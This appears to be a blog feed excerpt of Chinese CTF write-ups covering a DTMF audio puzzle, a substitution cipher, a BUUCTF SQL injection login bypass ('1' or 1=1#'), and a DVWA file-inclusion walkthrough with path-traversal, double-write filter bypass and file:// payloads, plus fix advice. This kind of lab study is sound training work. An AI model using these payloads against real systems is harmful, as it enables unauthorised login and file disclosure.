+<p><strong>BUUCTF: <a href="https://buuoj.cn/challenges"target="_blank" rel="noopener noreferrer">https://buuoj.cn/challenges</a></strong></p>
+<hr>
+<p>相关阅读</p>
+<ul>
+<li><a href="https://ctf-wiki.org/"target="_blank" rel="noopener noreferrer">CTF Wiki</a></li>
+<li><a href="https://blog.csdn.net/mochu7777777/article/details/105412940"target="_blank" rel="noopener noreferrer">BUUCTF：［WUSTCTF2020］girlfriend</a></li>
+</ul>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-98284f0bebfb.webp">
+    <img src="/images/blog/blog-98284f0bebfb.webp"
+         alt="题目页「［WUSTCTF2020］girlfriend 1」，附件 attachment.zip"
+         
+         loading="lazy" decoding="async" width="739" height="625"/>
+</a></p>
+<h2 id="题目描述">题目描述：</h2><p>得到的 flag 请包上 flag{} 提交。
+感谢 Iven Huang 师傅供题。
+比赛平台：https://ctfgame.w-ais.cn/</p>
+<h2 id="密文">密文：</h2><p>下载附件，得到attachment .zip压缩包，解压后得到girlfriend.zip压缩包。最后材料是girlfriend.wav和题目描述.txt。</p>
+<p>题目描述.txt内容如下：
+<a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-524b92c37af2.webp">
+    <img src="/images/blog/blog-524b92c37af2.webp"
+         alt="题干：I want a girl friend !!! 将结果用 wctf2020{} 再提交"
+         
+         loading="lazy" decoding="async" width="427" height="114"/>
+</a></p>
+<hr>
+<h2 id="解题思路">解题思路：</h2><p>1、尝试听girlfriend.wav音频文件，刚开始没有听出是手机键盘拨号声。后面看题解，得知是DTMF拨号音识别。
+<strong>Audacity显示</strong>
+<a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-6473cd6e33d4.webp">
+    <img src="/images/blog/blog-6473cd6e33d4.webp"
+         alt="一段蓝色波形条，就是 DTMF 拨号音的波形"
+         
+         loading="lazy" decoding="async" width="1600" height="148"/>
+</a></p>
+<p>使用dtmf2num程序识别拨号内容
+<a href="https://link.csdn.net/?from_id=105412940&amp;target=http://aluigi.altervista.org/mytoolz/dtmf2num.zip"target="_blank" rel="noopener noreferrer">dtmf2num下载地址</a></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl">dtmf2num.exe ..<span class="se">\资</span>料<span class="se">\g</span>irlfriend.wav
+</span></span><span class="line"><span class="cl">dtmf2num.exe 音频文件位置
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-1cedbf0aa671.webp">
+    <img src="/images/blog/blog-1cedbf0aa671.webp"
+         alt="dtmf2num 解析 girlfriend.wav，输出 DTMF numbers: 999666882777336…"
+         
+         loading="lazy" decoding="async" width="1224" height="703"/>
+</a></p>
+<p>得到如下的按键顺序、次数</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">999*666*88*2*777*33*6*999*4*4444*777*555*333*777*444*33*66*3*7777
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>2、对应手机上九宫格输入，得到最后的字符串为 <code>YOUAREMYGIRLFRIENDS</code></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-2956c9a45569.webp">
+    <img src="/images/blog/blog-2956c9a45569.webp"
+         alt="手机九宫格键盘，红框圈出 1–9 键与各自对应的字母"
+         
+         loading="lazy" decoding="async" width="640" height="480"/>
+</a></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">YOUAREMYGIRLFRIENDS
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="m">999</span>     ---&gt;   y
+</span></span><span class="line"><span class="cl"><span class="m">666</span>     ---&gt;   o
+</span></span><span class="line"><span class="cl"><span class="m">88</span>      ---&gt;   u
+</span></span><span class="line"><span class="cl"><span class="m">2</span>       ---&gt;   a
+</span></span><span class="line"><span class="cl"><span class="m">777</span>     ---&gt;   r
+</span></span><span class="line"><span class="cl"><span class="m">33</span>      ---&gt;   e
+</span></span><span class="line"><span class="cl"><span class="m">6</span>       ---&gt;   m
+</span></span><span class="line"><span class="cl"><span class="m">999</span>     ---&gt;   y
+</span></span><span class="line"><span class="cl"><span class="m">4</span>       ---&gt;   g
+</span></span><span class="line"><span class="cl"><span class="m">4444</span>    ---&gt;   i
+</span></span><span class="line"><span class="cl"><span class="m">777</span>     ---&gt;   r
+</span></span><span class="line"><span class="cl"><span class="m">555</span>     ---&gt;   l
+</span></span><span class="line"><span class="cl"><span class="m">333</span>     ---&gt;   f
+</span></span><span class="line"><span class="cl"><span class="m">777</span>     ---&gt;   r
+</span></span><span class="line"><span class="cl"><span class="m">444</span>     ---&gt;   i
+</span></span><span class="line"><span class="cl"><span class="m">33</span>      ---&gt;   e
+</span></span><span class="line"><span class="cl"><span class="m">66</span>      ---&gt;   n
+</span></span><span class="line"><span class="cl"><span class="m">3</span>       ---&gt;   d
+</span></span><span class="line"><span class="cl"><span class="m">7777</span>    ---&gt;   s
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">youaremygirlfriends
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="flag">flag：</h2><p>大写提交不成功，切换小写</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">flag<span class="o">{</span>youaremygirlfriends<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div>]]></content:encoded>
+    </item>
+    <item>
+      <title>BUUCTF 凯撒？替换？呵呵!</title>
+      <link>https://yuexuan521.github.io/zh/posts/buuctf-%E5%87%AF%E6%92%92%E6%9B%BF%E6%8D%A2%E5%91%B5%E5%91%B5/</link>
+      <pubDate>Thu, 14 Nov 2024 21:49:16 +0000</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/buuctf-%E5%87%AF%E6%92%92%E6%9B%BF%E6%8D%A2%E5%91%B5%E5%91%B5/</guid>
+      <description>BUUCTF 凯撒？替换？呵呵! Writeup：经过分析发现没有规律，尝试暴力破解。首先，可以肯定MTHJ的明文为flag，利用在线工具 quipqiup ，破解所有的可能。</description>
+      <content:encoded><![CDATA[<p><span class="post-figure-credited"><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-073f6c8f928d.webp">
+    <img src="/images/blog/blog-073f6c8f928d.webp"
+         alt="文章头图：蓝发少女插画，手写「刷题嘛~？」「一起听~」"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="640" height="360"/>
+</a><span class="image-credit">
+    © YueXuan ·
+    <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh-hans" rel="license noreferrer" target="_blank">CC BY-NC-SA 4.0</a> ·
+    <a href="/zh/posts/buuctf-%E5%87%AF%E6%92%92%E6%9B%BF%E6%8D%A2%E5%91%B5%E5%91%B5/">原文</a>
+</span>
+</span></p>
+<p><strong>BUUCTF: <a href="https://buuoj.cn/challenges"target="_blank" rel="noopener noreferrer">https://buuoj.cn/challenges</a></strong></p>
+<hr>
+<p>相关阅读</p>
+<ul>
+<li><a href="https://ctf-wiki.org/"target="_blank" rel="noopener noreferrer">CTF Wiki</a></li>
+</ul>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-6daedbd4ab2f.webp">
+    <img src="/images/blog/blog-6daedbd4ab2f.webp"
+         alt="题目页「凯撒？替换？呵呵! 1」，密文 MTHJ{CUBCGXGUGXWREXIP…"
+         
+         loading="lazy" decoding="async" width="738" height="531"/>
+</a></p>
+<h2 id="题目描述">题目描述：</h2><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">MTHJ{CUBCGXGUGXWREXIPOYAOEYFIGXWRXCHTKHFCOHCFDUCGTXZOHIXOEOWMEHZO}
+</span></span></code></pre></td></tr></table>
+</div>
+</div><hr>
+<h2 id="解题步骤">解题步骤：</h2><p>1、根据题目提示与密文特征，猜测为凯撒加密。尝试后，发现不是普通的凯撒加密。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d36721d44b46.webp">
+    <img src="/images/blog/blog-d36721d44b46.webp"
+         alt="凯撒偏移 0 到 25 的全部结果，偏移 0 仍是 mthj{cubcgx…"
+         
+         loading="lazy" decoding="async" width="1212" height="1225"/>
+</a></p>
+<p>2、经过分析发现没有规律，尝试暴力破解。首先，可以肯定MTHJ的明文为flag，利用在线工具 <a href="https://quipqiup.com/"target="_blank" rel="noopener noreferrer">quipqiup</a> ，破解所有的可能。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-fc6c4682613d.webp">
+    <img src="/images/blog/blog-fc6c4682613d.webp"
+         alt="quipqiup 网站：Puzzle 填密文、Clues 填 MTHJ=flag，点 Solve"
+         
+         loading="lazy" decoding="async" width="1600" height="643"/>
+</a></p>
+<p>3、
+第一步：输入密文（MTHJ{CUBCGXGUGXWREXIPOYAOEYFIGXWRXCHTKHFCOHCFDUCGTXZOHIXOEOWMEHZO}）
+第二步：输入提示（MTHJ=flag）
+第三步：点击Solve按钮，开始破解。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-8d849c923502.webp">
+    <img src="/images/blog/blog-8d849c923502.webp"
+         alt="quipqiup 首条结果：flag substitution cipher decryption is always easy just like a piece of cake"
+         
+         loading="lazy" decoding="async" width="1111" height="781"/>
+</a></p>
+<p>4、选择第一个结果，去除空格，加上花括号，作为flag。</p>
+<h2 id="flag">flag：</h2><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">flag{substitutioncipherdecryptionisalwayseasyjustlikeapieceofcake}
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>结束</strong></p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>BUUCTF [极客大挑战 2019]EasySQL 1</title>
+      <link>https://yuexuan521.github.io/zh/posts/buuctf-%E6%9E%81%E5%AE%A2%E5%A4%A7%E6%8C%91%E6%88%98-2019easysql-1/</link>
+      <pubDate>Wed, 02 Oct 2024 20:16:44 +0000</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/buuctf-%E6%9E%81%E5%AE%A2%E5%A4%A7%E6%8C%91%E6%88%98-2019easysql-1/</guid>
+      <description>BUUCTF [极客大挑战 2019]EasySQL 1 Writeup：没想到这道题这么简单，仅仅判断注入点flag就出来了，连sqlmap都没用。</description>
+      <content:encoded><![CDATA[<p><a class="post-img-view" data-fancybox="gallery" href="/images/ctf-writeups/1_1.png">
+    <img src="/images/ctf-writeups/1_1.png"
+         alt="文章开头的一张插画，蓝发少女配字「刷题嘛~?」「一起嘛~」"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="640" height="360"/>
+</a></p>
+<p><strong>BUUCTF: <a href="https://buuoj.cn/challenges"target="_blank" rel="noopener noreferrer">https://buuoj.cn/challenges</a></strong></p>
+<hr>
+<p>相关阅读</p>
+<ul>
+<li><a href="https://ctf-wiki.org/"target="_blank" rel="noopener noreferrer">CTF Wiki</a></li>
+</ul>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/ctf-writeups/1_2.png">
+    <img src="/images/ctf-writeups/1_2.png"
+         alt="BUUCTF 题目弹窗「［极客大挑战 2019］EasySQL 1」，带靶机信息、启动靶机按钮与 Flag 提交框"
+         
+         loading="lazy" decoding="async" width="742" height="628"/>
+</a></p>
+<h2 id="题目描述">题目描述：</h2><p>[极客大挑战 2019]EasySQL 1</p>
+<h2 id="密文">密文：</h2><hr>
+<h2 id="解题思路">解题思路：</h2><p><strong>1、根据题目提示，并且网站也存在输入框，尝试进行SQL注入。</strong></p>
+<p>首先，判断提交方式，随机输入数据
+<a class="post-img-view" data-fancybox="gallery" href="/images/ctf-writeups/1_3.png">
+    <img src="/images/ctf-writeups/1_3.png"
+         alt="黑底红字的 NO, Wrong username password!！！！，地址栏是 check.php?username=1&amp;password=1"
+         
+         loading="lazy" decoding="async" width="2158" height="361"/>
+</a></p>
+<p>提交数据出现在URL中，确定为GET提交方式</p>
+<p><strong>2、判断注入类型是字符型还是数字型</strong></p>
+<p>输入</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">1<span class="err">&#39;</span> 
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/ctf-writeups/1_4.png">
+    <img src="/images/ctf-writeups/1_4.png"
+         alt="黑色登录页，顶部一句「我是cl4y，是一个WEB开发程序员」，用户名填 1&rsquo; 、密码填 1"
+         
+         loading="lazy" decoding="async" width="1185" height="708"/>
+</a></p>
+<p>查看是否有报错信息
+<a class="post-img-view" data-fancybox="gallery" href="/images/ctf-writeups/1_5.png">
+    <img src="/images/ctf-writeups/1_5.png"
+         alt="SQL 报错 You have an error in your SQL syntax，提示 near &lsquo;1&rsquo;&rsquo; at line 1"
+         
+         loading="lazy" decoding="async" width="1990" height="219"/>
+</a></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">You have an error in your SQL syntax<span class="p">;</span> check the manual that corresponds to your MariaDB server version <span class="k">for</span> the right syntax to use near <span class="s1">&#39;1&#39;</span><span class="err">&#39;</span> at line <span class="m">1</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>出现语法错误提示，确定为字符型注入</p>
+<p><strong>3、判断注入点</strong></p>
+<p>使用</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">1<span class="err">&#39;</span> or <span class="nv">1</span><span class="o">=</span>1#
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>如果结果返回了全部的内容，可以判断存在注入点
+<a class="post-img-view" data-fancybox="gallery" href="/images/ctf-writeups/1_6.png">
+    <img src="/images/ctf-writeups/1_6.png"
+         alt="Login Success! 页面上显示 flag{60f94177-044e-40dd-8378-e49b803a8362}，地址栏带 1&rsquo; or 1=1#"
+         
+         loading="lazy" decoding="async" width="1557" height="829"/>
+</a></p>
+<p>没想到这道题这么简单，仅仅判断注入点flag就出来了，连sqlmap都没用</p>
+<h2 id="flag">flag：</h2><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">flag<span class="o">{</span>60f94177-044e-40dd-8378-e49b803a8362<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div>]]></content:encoded>
+    </item>
+    <item>
+      <title>网络安全 DVWA通关指南 DVWA File Inclusion（文件包含）</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-inclusion%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/</link>
+      <pubDate>Mon, 30 Sep 2024 12:23:22 +0000</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-inclusion%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/</guid>
+      <description>DVWA File Inclusion（文件包含） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
+      <content:encoded><![CDATA[<h2 id="dvwa-file-inclusion文件包含">DVWA File Inclusion（文件包含）</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a></p>
+<hr>
+<p>参考文献</p>
+<ul>
+<li><a href="https://www.cnblogs.com/linfangnan/p/13994655.html#dvwa-%E9%9D%B6%E5%9C%BA"target="_blank" rel="noopener noreferrer">WEB 安全靶场通关指南</a></li>
+</ul>
+<hr>
+<blockquote>
+<h3 id="本地文件包含lfi">本地文件包含(LFI)</h3><p>文件包含漏洞的产生原因是 PHP 语言在通过引入文件时，引用的文件名，用户可控，由于传入的文件名没有经过合理的校验，或者校验被绕过，从而操作了预想之外的文件，就可能导致意外的文件泄露甚至恶意的代码注入。</p>
+<p>当被包含的文件在服务器本地时，就形成的本地文件包含漏洞。</p>
+<h4 id="漏洞利用">漏洞利用</h4><p><strong>利用条件：</strong></p>
+<blockquote>
+<p>（1）include()等函数通过动态变量的方式引入包含文件； （2）用户能够控制该动态变量。</p>
+</blockquote>
+<h3 id="远程文件包含rfl">远程文件包含(RFL)</h3><p>服务器通过 PHP 的特性（函数）去包含任意文件时，由于要包含的这个文件来源过滤不严格，</p>
+<p>从而可以去包含一个恶意文件，攻击者就可以远程构造一个特定的恶意文件达到攻击目的。</p>
+<h4 id="漏洞利用-1">漏洞利用</h4><p><strong>条件：</strong> <code>php.ini</code> 中开启 <code>allow_url_include</code> 、 <code>allow_url_fopen</code> 选项。</p>
+<h3 id="修复建议">修复建议</h3><blockquote>
+<ol>
+<li>
+<p>禁止远程文件包含 <code>allow_url_include=off</code></p>
+</li>
+<li>
+<p>配置 <code>open_basedir=指定目录</code> ，限制访问区域。</p>
+</li>
+<li>
+<p>过滤 <code>../</code> 等特殊符号</p>
+</li>
+<li>
+<p>修改Apache日志文件的存放地址</p>
+</li>
+<li>
+<p>开启魔术引号 <code>magic_quotes_qpc=on</code></p>
+</li>
+<li>
+<p>尽量不要使用动态变量调用文件，直接写要包含的文件。</p>
+</li>
+</ol>
+</blockquote>
+</blockquote>
+<h2 id="low">Low</h2><p>1、分析网页源代码</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-php" data-lang="php"><span class="line"><span class="cl"><span class="o">&lt;?</span><span class="nx">php</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// The page we wish to display
+</span></span></span><span class="line"><span class="cl"><span class="nv">$file</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span> <span class="s1">&#39;page&#39;</span> <span class="p">];</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="cp">?&gt;</span><span class="err">
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p>没有任何过滤措施存在，同时使用GET方法传递参数。尝试查看file1.php文件</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-a6c64094d9df.webp">
+    <img src="/images/blog/blog-a6c64094d9df.webp"
+         alt="地址栏 ?page=file1.php（红框），页面显示 Hello admin 与 Your IP address is: 127.0.0.1"
+         
+         loading="lazy" decoding="async" width="1177" height="449"/>
+</a></p>
+<p>2、在URL输入不存在的路径，提交出现报错信息，得到文件的绝对路径</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">Warning: include(iviirjgiegij): failed to open stream: No such file or directory in D:\phpstudy_pro\WWW\DVWA-master\vulnerabilities\fi\index.php on line 36
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Warning: include(): Failed opening &#39;iviirjgiegij&#39; for inclusion (include_path=&#39;.;C:\php\pear;../../external/phpids/0.6/lib/&#39;) in D:\phpstudy_pro\WWW\DVWA-master\vulnerabilities\fi\index.php on line 36
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-c9dba41a39fc.webp">
+    <img src="/images/blog/blog-c9dba41a39fc.webp"
+         alt="?page=iviiigjegj 报 include 失败，错误信息暴露出站点绝对路径"
+         
+         loading="lazy" decoding="async" width="1599" height="285"/>
+</a></p>
+<p>3、使用相对路径访问fi.php，路径为D:\phpstudy_pro\WWW\DVWA-master\hackable\flags\fi.php。</p>
+<p>相对路径计算如下：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">..\..\hackable\flags\fi.php
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>成功访问到fi.php文件</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-838a128e434e.webp">
+    <img src="/images/blog/blog-838a128e434e.webp"
+         alt="用 ?page=....\hackable\flags\fi.php 读到 flags 里的内容"
+         
+         loading="lazy" decoding="async" width="945" height="184"/>
+</a></p>
+<h2 id="medium">Medium</h2><p>1、分析网页源代码</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-php" data-lang="php"><span class="line"><span class="cl"><span class="o">&lt;?</span><span class="nx">php</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// The page we wish to display
+</span></span></span><span class="line"><span class="cl"><span class="nv">$file</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span> <span class="s1">&#39;page&#39;</span> <span class="p">];</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// Input validation
+</span></span></span><span class="line"><span class="cl"><span class="nv">$file</span> <span class="o">=</span> <span class="nx">str_replace</span><span class="p">(</span> <span class="k">array</span><span class="p">(</span> <span class="s2">&#34;http://&#34;</span><span class="p">,</span> <span class="s2">&#34;https://&#34;</span> <span class="p">),</span> <span class="s2">&#34;&#34;</span><span class="p">,</span> <span class="nv">$file</span> <span class="p">);</span>
+</span></span><span class="line"><span class="cl"><span class="c1">// 使用str_replace函数移除$file字符串中所有的&#34;http://&#34;和&#34;https://&#34;子串。
+</span></span></span><span class="line"><span class="cl"><span class="nv">$file</span> <span class="o">=</span> <span class="nx">str_replace</span><span class="p">(</span> <span class="k">array</span><span class="p">(</span> <span class="s2">&#34;../&#34;</span><span class="p">,</span> <span class="s2">&#34;..</span><span class="se">\&#34;</span><span class="s2">&#34;</span> <span class="p">),</span> <span class="s2">&#34;&#34;</span><span class="p">,</span> <span class="nv">$file</span> <span class="p">);</span>
+</span></span><span class="line"><span class="cl"><span class="c1">// 继续使用str_replace函数，这次移除$file中所有向上一级目录的路径指示符，无论是&#34;../&#34;还是&#34;..\&#34;（考虑到不同操作系统的路径分隔符）。
+</span></span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="cp">?&gt;</span><span class="err">
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p>2、使用str_replace函数对输入的文件路径进行过滤，因为使用的是str_replace函数，所以可以使用双写绕过。构造Payload如下：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">..././..././hackable/flags/fi.php
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>拼接到URL中提交，绕过成功</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-f983897afce6.webp">
+    <img src="/images/blog/blog-f983897afce6.webp"
+         alt="换成 ?page=../../hackable/flags/fi.php 同样读到内容"
+         
+         loading="lazy" decoding="async" width="961" height="178"/>
+</a></p>
+<h2 id="high">High</h2><p>1、分析网页源代码</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-php" data-lang="php"><span class="line"><span class="cl"><span class="o">&lt;?</span><span class="nx">php</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// The page we wish to display
+</span></span></span><span class="line"><span class="cl"><span class="nv">$file</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span> <span class="s1">&#39;page&#39;</span> <span class="p">];</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// Input validation
+</span></span></span><span class="line"><span class="cl"><span class="c1">// 使用fnmatch函数检查$file是否匹配模式&#34;file*&#34;
+</span></span></span><span class="line"><span class="cl"><span class="c1">// fnmatch用于实现shell风格的通配符匹配，这里的&#34;file*&#34;会匹配以&#34;file&#34;开头的任何字符串。
+</span></span></span><span class="line"><span class="cl"><span class="k">if</span><span class="p">(</span> <span class="o">!</span><span class="nx">fnmatch</span><span class="p">(</span> <span class="s2">&#34;file*&#34;</span><span class="p">,</span> <span class="nv">$file</span> <span class="p">)</span> <span class="o">&amp;&amp;</span> <span class="nv">$file</span> <span class="o">!=</span> <span class="s2">&#34;include.php&#34;</span> <span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="c1">// This isn&#39;t the page we want!
+</span></span></span><span class="line"><span class="cl">    <span class="k">echo</span> <span class="s2">&#34;ERROR: File not found!&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">    <span class="k">exit</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="cp">?&gt;</span><span class="err">
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p>2、使用fnmatch函数函数，虽然只能包含&quot;file&quot;开头的文件，但我们可以使用file伪协议读取到文件。（这个地方需要文件的绝对路径，与Low级别不同，这里的报错信息需要提交以file开头的不存在文件或路径，否则会返回统一错误页面）</p>
+<p>构造Payload如下：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">file:///D:\phpstudy_pro\WWW\DVWA-master\hackable\flags\fi.php
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>拼接到URL中提交，包含文件成功</p>
